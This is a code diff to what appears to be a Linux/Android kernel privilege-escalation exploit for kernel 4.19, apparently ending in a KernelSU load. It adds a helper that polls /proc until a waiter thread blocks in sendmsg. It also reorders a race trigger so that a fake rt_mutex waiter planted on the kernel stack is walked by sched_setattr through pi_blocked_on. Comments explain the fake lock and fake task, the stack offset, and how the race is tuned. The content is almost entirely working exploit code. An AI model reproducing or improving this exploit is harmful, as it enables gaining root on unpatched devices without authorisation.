@@ -217,6 +217,55 @@ int wait_thread_sleeping(int tid, int max_polls) {
   return 0;
 }
 
+/* Stricter replacement for the consumer-side trigger guard: the waiter is
+ * only "ready" when it is (a) sleeping and (b) its current syscall is
+ * sendmsg (211).  The only blocking point after ___sys_sendmsg's
+ * move_addr_to_kernel(..., &address) is tcp_sendmsg's sk_stream_wait_memory,
+ * so this proves the fake waiter bytes are already on the kernel stack at
+ * stack_top-0x338 before sched_setattr walks pi_blocked_on. */
+int wait_thread_sendmsg_blocked(int tid, int max_polls) {
+  char path[96];
+  int ok_rounds = 0;
+  snprintf(path, sizeof(path), "/proc/self/task/%d/syscall", tid);
+  for (int i = 0; i < max_polls; i++) {
+    int slept = 0, in_sendmsg = 0;
+    char stpath[96];
+    snprintf(stpath, sizeof(stpath), "/proc/self/task/%d/stat", tid);
+    int fd = open(stpath, O_RDONLY | O_CLOEXEC);
+    if (fd >= 0) {
+      char buf[512];
+      ssize_t n = read(fd, buf, sizeof(buf) - 1);
+      close(fd);
+      if (n > 0) {
+        buf[n] = 0;
+        char *rp = strrchr(buf, ')');
+        if (rp && rp[1] == ' ' && (rp[2] == 'S' || rp[2] == 'D'))
+          slept = 1;
+      }
+    }
+    fd = open(path, O_RDONLY | O_CLOEXEC);
+    if (fd >= 0) {
+      char sbuf[192];
+      ssize_t n = read(fd, sbuf, sizeof(sbuf) - 1);
+      close(fd);
+      if (n > 0) {
+        sbuf[n] = 0;
+        if (sbuf[0] != 'r' && sbuf[0] != '-') {
+          long nr = strtol(sbuf, NULL, 10);
+          if (nr == SYS_sendmsg) in_sendmsg = 1;
+        }
+      }
+    }
+    if (slept && in_sendmsg) {
+      if (++ok_rounds >= 2) return 1;
+    } else {
+      ok_rounds = 0;
+    }
+    usleep(2000);
+  }
+  return 0;
+}
+
 void do_pselect_fake_lock_route(void) {
   if (!page_base || !fake_lock || !fake_task) {
     pr_error("sendmsg route missing page=%016zx lock=%016zx task=%016zx\n",
@@ -244,9 +293,17 @@ void do_pselect_fake_lock_route(void) {
     atomic_store(&consumer_success, 0);
     atomic_store(&punch_consume_stop, 0);
     atomic_store(&main_route_delay_usec, 0);
-    atomic_store(&punch_consume_go, attempt);
 
+    /* 4.19 direct route race (same class as the slide route): consumer_thread
+     * must not see punch_consume_go before this thread has entered
+     * carrier_sendmsg_block().  If the store precedes the pr_info(), the
+     * waiter can be caught sleeping inside the stdio write() with the stale
+     * pi_blocked_on still pointing at its stack - rt_mutex_adjust_prio_chain
+     * then walks garbage and spins forever (observed hang right after this
+     * log line, before ksu_load).  Print first, then arm the consumer, then
+     * enter sendmsg immediately. */
     pr_info("sendmsg route attempt=%d waiter parked on stack\n", attempt);
+    atomic_store(&punch_consume_go, attempt);
     errno = 0;
     int sr = carrier_sendmsg_block(fd, waiter, 0x50);
     int se = errno;
